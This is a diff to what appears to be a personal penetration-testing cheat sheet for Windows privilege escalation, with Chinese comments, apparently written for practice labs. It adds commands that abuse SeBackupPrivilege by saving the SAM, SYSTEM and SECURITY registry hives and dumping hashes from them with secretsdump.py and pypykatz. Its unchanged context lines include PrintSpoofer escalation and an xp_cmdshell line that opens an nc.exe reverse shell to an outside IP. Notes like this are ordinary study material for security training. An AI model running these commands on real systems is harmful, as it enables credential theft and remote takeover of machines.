@@ -1418,7 +1418,7 @@ PrintSpoofer64.exe
 PrintSpoofer64.exe -i -c "powershell -ep bypass"        #优先用这个 土豆很多问题
 PrintSpoofer64.exe -i -c cmd.exe
 
-00SE backup ! 
+00SE seBackupPrivilege ! 
 
 where.exe /r C:\ SAM                          # 可以先查找位置，然后让mimikatz 弄，不用下载一次     一些old的 比ing 的还好用
 where.exe /r C:\ SYSTEM	                  # 可以先查找位置，然后让mimikatz 弄，不用下载一次
@@ -2208,7 +2208,22 @@ powershell -ep bypass
 xp_cmdshell "C:\Users\Public\PrintSpoofer64.exe -c C:\Users\Public\nc.exe 10.10.237.147 4444 -e cmd.exe"
 PrintSpoofer64.exe -i -c cmd.exe
 
-### SE
+### SeBackupPrivilege!
+
+情境一： reg save（本地 SAM / LSA，工作站常用）
+
+reg save HKLM\SAM SAM
+reg save HKLM\SYSTEM  SYSTEM
+reg save HKLM\SECURITY C:\temp\SECURITY.hive
+
+secretsdump.py -sam SAM.hive -system SYSTEM.hive -security SECURITY.hive LOCAL 
+
+pypykatz registry --sam SAM.hive SYSTEM.hive
+
+情景二： diskshadow + robocopy /B（DC 拿 ntds.dit）
+
+遇到习题再补充
+
 
 
 #### History!
